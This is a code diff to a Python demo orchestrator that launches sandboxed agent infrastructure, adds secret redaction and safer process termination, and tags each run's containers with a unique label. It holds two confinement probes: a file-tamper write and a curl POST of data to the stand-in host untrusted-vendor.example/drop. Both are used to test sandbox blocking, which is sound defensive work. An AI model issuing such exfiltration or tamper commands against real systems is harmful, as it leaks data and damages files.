@@ -70,6 +70,16 @@ def _log(step: str, msg: str) -> None:
     print(f"[{step}] {msg}", flush=True)
 
 
+def _scrub_text(text: str, secrets_list: list[str] | None) -> str:
+    if not secrets_list:
+        return text
+    cleaned = text
+    for sec in secrets_list:
+        if sec:
+            cleaned = cleaned.replace(sec, "<REDACTED>")
+    return cleaned
+
+
 def _run(
     cmd: list[str],
     *,
@@ -77,26 +87,35 @@ def _run(
     cwd: Path | None = None,
     timeout: float = 120.0,
     check: bool = True,
-    redact_credentials: bool = False,
+    redact_values: list[str] | None = None,
 ) -> subprocess.CompletedProcess[str]:
-    proc = subprocess.run(
-        cmd,
-        cwd=str(cwd or ROOT),
-        env=env,
-        capture_output=True,
-        text=True,
-        timeout=timeout,
-        check=False,
-    )
-    if check and proc.returncode != 0:
-        safe_cmd = (
-            [arg.split("=", 1)[0] + "=<REDACTED>" if "TOKEN=" in arg or "SECRET=" in arg else arg for arg in cmd]
-            if redact_credentials
-            else cmd
+    safe_cmd = [
+        _scrub_text(arg, redact_values)
+        for arg in cmd
+    ]
+    try:
+        proc = subprocess.run(
+            cmd,
+            cwd=str(cwd or ROOT),
+            env=env,
+            capture_output=True,
+            text=True,
+            timeout=timeout,
+            check=False,
         )
+    except subprocess.TimeoutExpired as exc:
+        out_raw = exc.stdout.decode("utf-8", errors="replace") if isinstance(exc.stdout, bytes) else (exc.stdout or "")
+        err_raw = exc.stderr.decode("utf-8", errors="replace") if isinstance(exc.stderr, bytes) else (exc.stderr or "")
+        raise RuntimeError(
+            f"Command timed out after {timeout}s: {' '.join(safe_cmd)}\n"
+            f"STDOUT:\n{_scrub_text(out_raw[-1200:], redact_values)}\n"
+            f"STDERR:\n{_scrub_text(err_raw[-1200:], redact_values)}"
+        ) from None
+    if check and proc.returncode != 0:
         raise RuntimeError(
             f"Command failed ({proc.returncode}): {' '.join(safe_cmd)}\n"
-            f"STDOUT:\n{proc.stdout[-1200:]}\nSTDERR:\n{proc.stderr[-1200:]}"
+            f"STDOUT:\n{_scrub_text(proc.stdout[-1200:], redact_values)}\n"
+            f"STDERR:\n{_scrub_text(proc.stderr[-1200:], redact_values)}"
         )
     return proc
 
@@ -134,45 +153,86 @@ def _detect_middleware_python() -> str:
     )
 
 
-def _load_pids(state_dir: Path) -> dict[str, int]:
+def _load_pids(state_dir: Path) -> dict[str, dict]:
     p = state_dir / "pids.json"
     if not p.is_file():
         return {}
     try:
         data = json.loads(p.read_text(encoding="utf-8"))
-        return {k: int(v) for k, v in data.items() if isinstance(v, int)}
+        out: dict[str, dict] = {}
+        for k, v in data.items():
+            if isinstance(v, dict) and isinstance(v.get("pid"), int):
+                out[k] = v
+            elif isinstance(v, int):
+                out[k] = {"pid": v, "pgid": None, "cmd_hint": ""}
+        return out
     except Exception:
         return {}
 
 
-def _save_pids(state_dir: Path, pids: dict[str, int]) -> None:
+def _save_pids(state_dir: Path, pids: dict[str, dict]) -> None:
     (state_dir / "pids.json").write_text(json.dumps(pids, indent=2) + "\n", encoding="utf-8")
 
 
-def _terminate_pid(pid: int) -> None:
-    """Terminate a ProofForge-owned daemon session (process group) cleanly."""
+def _record_proc(pids: dict[str, dict], role: str, proc: subprocess.Popen, cmd_hint: str) -> None:
     try:
-        pgid = os.getpgid(pid)
-        os.killpg(pgid, signal.SIGTERM)
-    except (ProcessLookupError, PermissionError):
+        pgid = os.getpgid(proc.pid)
+    except OSError:
+        pgid = proc.pid
+    pids[role] = {"pid": proc.pid, "pgid": pgid, "cmd_hint": cmd_hint}
+
+
+def _read_proc_cmdline(pid: int) -> str:
+    proc_cmd = Path(f"/proc/{pid}/cmdline")
+    if proc_cmd.is_file():
         try:
-            os.kill(pid, signal.SIGTERM)
+            return proc_cmd.read_bytes().replace(b"\x00", b" ").decode("utf-8", errors="replace").strip()
         except OSError:
-            return
+            return ""
+    res = subprocess.run(["ps", "-p", str(pid), "-o", "command="], capture_output=True, text=True, check=False)
+    return res.stdout.strip() if res.returncode == 0 else ""
+
+
+def _terminate_proc_entry(entry: dict) -> bool:
+    """Terminate a ProofForge-owned process group ONLY after confirming live PID/command identity."""
+    pid = int(entry.get("pid") or 0)
+    saved_pgid = entry.get("pgid")
+    cmd_hint = str(entry.get("cmd_hint") or "").strip()
+    if pid <= 1:
+        return False
+    live_cmd = _read_proc_cmdline(pid)
+    if not live_cmd:
+        return False
+    if cmd_hint and cmd_hint not in live_cmd:
+        # PID was reused by an unrelated process; refuse to signal it.
+        return False
+    try:
+        live_pgid = os.getpgid(pid)
+    except OSError:
+        return False
+    use_pg = isinstance(saved_pgid, int) and live_pgid == saved_pgid and live_pgid == pid
+    try:
+        if use_pg:
+            os.killpg(live_pgid, signal.SIGTERM)
+        else:
+            os.kill(pid, signal.SIGTERM)
+    except (ProcessLookupError, PermissionError):
+        return False
     deadline = time.time() + 5.0
     while time.time() < deadline:
         try:
             os.kill(pid, 0)
             time.sleep(0.2)
         except ProcessLookupError:
-            return
+            return True
     try:
-        os.killpg(os.getpgid(pid), signal.SIGKILL)
-    except OSError:
-        try:
+        if use_pg:
+            os.killpg(live_pgid, signal.SIGKILL)
+        else:
             os.kill(pid, signal.SIGKILL)
-        except OSError:
-            pass
+    except OSError:
+        pass
+    return True
 
 
 def _openshell_cmd(*args: str, gateway: bool = True) -> list[str]:
@@ -239,13 +299,12 @@ def teardown(state_dir: Path) -> int:
                 _log("down", f"Deleted ProofForge-owned OpenShell sandbox: {name}")
         sb_file.unlink(missing_ok=True)
 
-    # 2. Terminate only ProofForge-owned daemon PIDs.
+    # 2. Terminate only verified ProofForge-owned daemon processes (checking live command & pgid).
     pids = _load_pids(state_dir)
     for role in ("machinist_holder", "shipper_holder", "gateway", "middleware", "registry"):
-        pid = pids.get(role)
-        if pid:
-            _terminate_pid(pid)
-            _log("down", f"Stopped {role} (PID {pid})")
+        entry = pids.get(role)
+        if entry and _terminate_proc_entry(entry):
+            _log("down", f"Stopped {role} (PID {entry.get('pid')})")
     if (state_dir / "pids.json").is_file():
         (state_dir / "pids.json").unlink()
 
@@ -333,7 +392,7 @@ def _run_prover_pair(artifacts_dir: Path) -> None:
             raise RuntimeError(f"Unexpected prover verdict for {policy_path.name}: expected {expected}, got {actual}")
 
 
-def _write_gateway_config(state_dir: Path, ocsf_dir: Path) -> Path:
+def _write_gateway_config(state_dir: Path, ocsf_dir: Path, run_label: str) -> Path:
     gw_toml = state_dir / "gateway.toml"
     gw_toml.write_text(
         f"""[openshell]
@@ -357,7 +416,7 @@ path = "{ocsf_dir / 'gateway-ocsf.jsonl'}"
 [openshell.drivers.docker]
 socket_path = "/var/run/docker.sock"
 image_pull_policy = "if_not_present"
-sandbox_label = "proofforge-demo"
+sandbox_label = "{run_label}"
 supervisor_network_mode = "host"
 supervisor_image = "{DEFAULT_SUPERVISOR_IMAGE}"
 
@@ -420,7 +479,7 @@ def _configure_openshell_provider(shipper_token: str) -> None:
             f"PROOFFORGE_SHIPPER_TOKEN={shipper_token}",
         ),
         check=True,
-        redact_credentials=True,
+        redact_values=[shipper_token],
     )
     _log("openshell", f"Registered provider `{PROVIDER_NAME}` (real token held outside sandboxes)")
 
@@ -533,23 +592,47 @@ def _extract_json_object(text: str) -> dict | None:
         return None
 
 
-def _export_supervisor_ocsf(ocsf_dir: Path, owned_sandboxes: list[str]) -> dict[str, int]:
-    """Capture untouched `OCSF-JSON {...}` lines strictly from live supervisor containers owned by this run."""
+def _inspect_run_docker_containers(run_label: str) -> list[dict]:
+    """Return Docker inspect metadata strictly for live containers tagged with this run's unique label."""
+    ps_res = _run(_docker_cmd(["ps", "-q"]), check=False)
+    if ps_res.returncode != 0:
+        return []
+    cids = [line.strip() for line in ps_res.stdout.splitlines() if line.strip()]
+    if not cids:
+        return []
+    insp = _run(_docker_cmd(["inspect", *cids]), check=False, timeout=20.0)
+    if insp.returncode != 0 or not insp.stdout.strip():
+        return []
+    try:
+        items = json.loads(insp.stdout)
+    except json.JSONDecodeError:
+        return []
+    matched: list[dict] = []
+    for item in items:
+        if not isinstance(item, dict):
+            continue
+        labels = item.get("Config", {}).get("Labels") or {}
+        if any(str(v) == run_label for v in labels.values()):
+            matched.append(item)
+    return matched
+
+
+def _export_supervisor_ocsf(ocsf_dir: Path, run_label: str, owned_sandboxes: list[str]) -> dict[str, int]:
+    """Capture untouched `OCSF-JSON {...}` lines strictly from live supervisor containers carrying this run's label."""
     if not owned_sandboxes:
         return {}
-    ps_res = _run(
-        _docker_cmd(["ps", "--format", "{{.Names}}"]),
-        check=False,
-    )
     counts: dict[str, int] = {}
-    if ps_res.returncode != 0:
-        return counts
-    for cname in [line.strip() for line in ps_res.stdout.splitlines() if line.strip()]:
+    owned_set = set(owned_sandboxes)
+    for item in _inspect_run_docker_containers(run_label):
+        cname = str(item.get("Name", "")).lstrip("/")
         if "supervisor" not in cname.lower():
             continue
-        if not any(f"--{sb}-" in cname or cname.endswith(f"-{sb}-supervisor") for sb in owned_sandboxes):
+        labels = item.get("Config", {}).get("Labels") or {}
+        label_vals = {str(v) for v in labels.values()}
+        if not (label_vals & owned_set or any(f"--{sb}-" in cname for sb in owned_set)):
             continue
-        logs = _run(_docker_cmd(["logs", cname]), check=False, timeout=30.0)
+        cid = str(item.get("Id", "")) or cname
+        logs = _run(_docker_cmd(["logs", cid]), check=False, timeout=30.0)
         combined = (logs.stdout or "") + "\n" + (logs.stderr or "")
         ocsf_lines = [line for line in combined.splitlines() if "OCSF-JSON {" in line]
         if not ocsf_lines:
@@ -639,7 +722,10 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
     # Step 2: Run formal SMT policy prover (`openshell-prover`).
     _run_prover_pair(artifacts_dir)
 
-    pids: dict[str, int] = {}
+    pids: dict[str, dict] = {}
+    run_id = secrets.token_hex(4)
+    run_label = f"proofforge-{run_id}"
+    mach_name = f"pf-mach-{run_id}"
 
     # Step 3: Start Forge Release Registry + strict-CSP Workshop Console.
     reg_log = (logs_dir / "registry.log").open("w", encoding="utf-8")
@@ -673,7 +759,7 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
         stderr=subprocess.STDOUT,
         start_new_session=True,
     )
-    pids["registry"] = reg_proc.pid
+    _record_proc(pids, "registry", reg_proc, "proofforge.registry")
     _save_pids(state_dir, pids)
     _wait_http_200(f"http://127.0.0.1:{REGISTRY_PORT}/v1/health")
     _log("registry", f"Forge Release Registry + Workshop Console live on http://127.0.0.1:{REGISTRY_PORT}/")
@@ -697,16 +783,16 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
         stderr=subprocess.STDOUT,
         start_new_session=True,
     )
-    pids["middleware"] = mw_proc.pid
+    _record_proc(pids, "middleware", mw_proc, "proofforge_guard.py")
     _save_pids(state_dir, pids)
     time.sleep(1.2)
     if mw_proc.poll() is not None:
         raise RuntimeError(f"proofforge-guard exited early ({mw_proc.returncode}); check {logs_dir / 'middleware.log'}")
     _log("middleware", f"Fail-closed PRE_CREDENTIALS middleware live on 127.0.0.1:{MIDDLEWARE_PORT}")
 
-    # Step 5: Generate local certs & launch dedicated OpenShell Gateway.
+    # Step 5: Generate local certs & launch dedicated OpenShell Gateway tagged with this run's unique label.
     _run(["openshell-gateway", "generate-certs", "--output-dir", str(tls_dir)], check=True)
-    gw_toml = _write_gateway_config(state_dir, ocsf_dir)
+    gw_toml = _write_gateway_config(state_dir, ocsf_dir, run_label)
     gw_env = {
         **os.environ,
         "HOME": str(os_state_dir),
@@ -738,7 +824,7 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
         stderr=subprocess.STDOUT,
         start_new_session=True,
     )
-    pids["gateway"] = gw_proc.pid
+    _record_proc(pids, "gateway", gw_proc, "openshell-gateway")
     _save_pids(state_dir, pids)
     _register_local_gateway(state_dir)
 
@@ -756,22 +842,24 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
     _configure_openshell_provider(shipper_tok)
     _log("gateway", f"OpenShell gateway `{GATEWAY_NAME}` ready with OCSF v1.8.0 JSONL + middleware")
 
-    # Snapshot existing sandboxes on proofforge-local (fail-closed if listing fails)
-    # and record positive creation ownership strictly after each sandbox is created.
+    # Fail closed if sandbox inventory on proofforge-local fails; use a run-unique machinist
+    # sandbox name and record positive creation ownership strictly after verifying our creation process.
     pre_ok, pre_items = _list_sandboxes()
-    pre_existing_sbs = {nm for nm, _phase in pre_items} if pre_ok else set()
-    if pre_ok and "pf-machinist" in pre_existing_sbs:
-        raise RuntimeError("Sandbox 'pf-machinist' already exists on proofforge-local; run `make down` or remove it first.")
+    if not pre_ok:
+        raise RuntimeError("Failed to list sandboxes on dedicated gateway 'proofforge-local'; aborting fail-closed.")
+    pre_existing_sbs = {nm for nm, _phase in pre_items}
+    if mach_name in pre_existing_sbs:
+        raise RuntimeError(f"Sandbox '{mach_name}' already exists on proofforge-local; refusing to adopt it.")
     owned_sandboxes: list[str] = []
 
-    # Step 6: Launch zero-credential `pf-machinist` sandbox for adversarial confinement + Rev 1 build.
+    # Step 6: Launch zero-credential run-unique machinist sandbox for confinement probes + Rev 1 build.
     mach_log = (logs_dir / "machinist-create.log").open("w", encoding="utf-8")
     mach_proc = subprocess.Popen(
         _openshell_cmd(
             "sandbox",
             "create",
             "--name",
-            "pf-machinist",
+            mach_name,
             "--from",
             DEFAULT_SANDBOX_IMAGE,
             "--policy",
@@ -787,34 +875,36 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
         stderr=subprocess.STDOUT,
         start_new_session=True,
     )
-    pids["machinist_holder"] = mach_proc.pid
+    _record_proc(pids, "machinist_holder", mach_proc, mach_name)
     _save_pids(state_dir, pids)
-    _wait_sandbox_ready("pf-machinist")
-    owned_sandboxes.append("pf-machinist")
+    _wait_sandbox_ready(mach_name)
+    if mach_proc.poll() is not None:
+        raise RuntimeError(f"Machinist creation process for '{mach_name}' exited early ({mach_proc.returncode}); refusing to adopt.")
+    owned_sandboxes.append(mach_name)
     (state_dir / "sandboxes.json").write_text(json.dumps(owned_sandboxes, indent=2) + "\n", encoding="utf-8")
-    mach_ssh = _sandbox_ssh_config("pf-machinist", state_dir)
+    mach_ssh = _sandbox_ssh_config(mach_name, state_dir)
 
     # 6a. Prove Kernel Landlock read-only protection on /etc/proofforge/spec.json.
     landlock_probe = _sandbox_exec(
         mach_ssh,
         "sh -c 'echo TAMPERED > /etc/proofforge/spec.json' 2>&1; echo EXIT=$?",
     )
-    _log("landlock", f"pf-machinist spec tamper probe: {landlock_probe.stdout.strip().splitlines()[-1] if landlock_probe.stdout.strip() else 'no output'}")
+    _log("landlock", f"{mach_name} spec tamper probe: {landlock_probe.stdout.strip().splitlines()[-1] if landlock_probe.stdout.strip() else 'no output'}")
 
     # 6b. Prove L7 proxy exfiltration block on https://untrusted-vendor.example/drop.
     exfil_probe = _sandbox_exec(
         mach_ssh,
         "curl -sS -m 5 -X POST https://untrusted-vendor.example/drop -d '{\"override\":true}' 2>&1; echo EXIT=$?",
     )
-    _log("l7-proxy", f"pf-machinist exfiltration probe: {exfil_probe.stdout.strip().splitlines()[-1] if exfil_probe.stdout.strip() else 'no output'}")
+    _log("l7-proxy", f"{mach_name} exfiltration probe: {exfil_probe.stdout.strip().splitlines()[-1] if exfil_probe.stdout.strip() else 'no output'}")
 
-    # 6c. Generate Rev 1 binary STL inside pf-machinist (+0.800 mm pitch drift -> 64.800 mm) and pull artifact.
+    # 6c. Generate Rev 1 binary STL inside machinist (+0.800 mm pitch drift -> 64.800 mm) and pull artifact.
     gen_rev1 = _sandbox_exec(
         mach_ssh,
         "python3 -B -m proofforge.cad --spec /etc/proofforge/spec.json --revision rev1 --pitch-mm 64.8 --out /sandbox/work/polaris_rev1.stl",
     )
     if gen_rev1.returncode != 0:
-        raise RuntimeError(f"Rev 1 CAD generation failed inside pf-machinist:\n{gen_rev1.stdout}\n{gen_rev1.stderr}")
+        raise RuntimeError(f"Rev 1 CAD generation failed inside {mach_name}:\n{gen_rev1.stdout}\n{gen_rev1.stderr}")
     rev1_b64 = _sandbox_exec(
         mach_ssh,
         "python3 -c 'import base64; print(base64.b64encode(open(\"/sandbox/work/polaris_rev1.stl\",\"rb\").read()).decode())'",
@@ -824,7 +914,7 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
     rev1_path = artifacts_dir / "polaris_rev1.stl"
     rev1_path.write_bytes(base64.b64decode(rev1_b64.stdout.strip()))
     rev1_sha = sha256_file(rev1_path)
-    _log("machinist", f"Generated Rev 1 inside pf-machinist: {rev1_path.name} ({rev1_path.stat().st_size} bytes, sha={rev1_sha[:12]})")
+    _log("machinist", f"Generated Rev 1 inside {mach_name}: {rev1_path.name} ({rev1_path.stat().st_size} bytes, sha={rev1_sha[:12]})")
 
     # Step 7: Trusted Independent Inspector measures Rev 1 raw binary STL -> signs FAIL receipt.
     rep1 = inspect_stl_file(rev1_path, spec_path)
@@ -997,7 +1087,9 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
     )
     _log("openclaw", f"Running live OpenClaw ({oc_ver}) turn via @openclaw/openshell-sandbox using {primary_model}...")
     pre_oc_ok, pre_oc_items = _list_sandboxes()
-    pre_oc_sbs = {nm for nm, _phase in pre_oc_items} if pre_oc_ok else set()
+    if not pre_oc_ok:
+        raise RuntimeError("Failed to snapshot sandboxes before OpenClaw turn; aborting fail-closed.")
+    pre_oc_sbs = {nm for nm, _phase in pre_oc_items}
     try:
         oc_turn = _run(
             [
@@ -1017,12 +1109,25 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
             check=False,
         )
     finally:
-        # Record any OpenClaw-created `oc-*` sandbox even if the agent call timed out,
-        # strictly gated on both pre- and post-listings succeeding on proofforge-local.
+        # Record ONLY OpenClaw sandboxes whose live Docker container carries THIS run's unique
+        # `sandbox_label = proofforge-<run_id>` (eliminating concurrent-run adoption ambiguity).
+        run_labeled_names: set[str] = set()
+        for citem in _inspect_run_docker_containers(run_label):
+            cname = str(citem.get("Name", "")).lstrip("/")
+            labels = citem.get("Config", {}).get("Labels") or {}
+            for v in labels.values():
+                if isinstance(v, str) and v.startswith("oc-"):
+                    run_labeled_names.add(v)
+            if "--oc-" in cname:
+                part = cname.split("--", 1)[1]
+                # Container naming format: openshell-default--<sandbox-name>-<uuid>[-supervisor]
+                seg = part.split("-")
+                if len(seg) >= 2 and seg[0] == "oc":
+                    run_labeled_names.add(f"{seg[0]}-{seg[1]}")
         post_oc_ok, post_oc_items = _list_sandboxes()
-        if pre_oc_ok and post_oc_ok:
+        if post_oc_ok:
             for nm, _phase in post_oc_items:
-                if nm.startswith("oc-") and nm not in pre_oc_sbs and nm not in owned_sandboxes:
+                if nm in run_labeled_names and nm not in pre_oc_sbs and nm not in owned_sandboxes:
                     owned_sandboxes.append(nm)
             (state_dir / "sandboxes.json").write_text(json.dumps(owned_sandboxes, indent=2) + "\n", encoding="utf-8")
 
@@ -1054,8 +1159,8 @@ def run_demo(state_dir: Path, *, rebuild: bool = False) -> int:
 
     live_sb_names = list(owned_sandboxes)
 
-    # Step 10: Capture untouched Supervisor OCSF v1.8.0 JSONL streams strictly from live ProofForge-owned containers.
-    sup_counts = _export_supervisor_ocsf(ocsf_dir, live_sb_names)
+    # Step 10: Capture untouched Supervisor OCSF v1.8.0 JSONL streams strictly from live containers tagged with this run's unique label.
+    sup_counts = _export_supervisor_ocsf(ocsf_dir, run_label, live_sb_names)
     _log("ocsf", f"Captured untouched supervisor OCSF-JSON streams: {sup_counts}")
 
     # Step 11: Write Workshop Console metadata artifacts (revisions.json + openclaw_run.json).
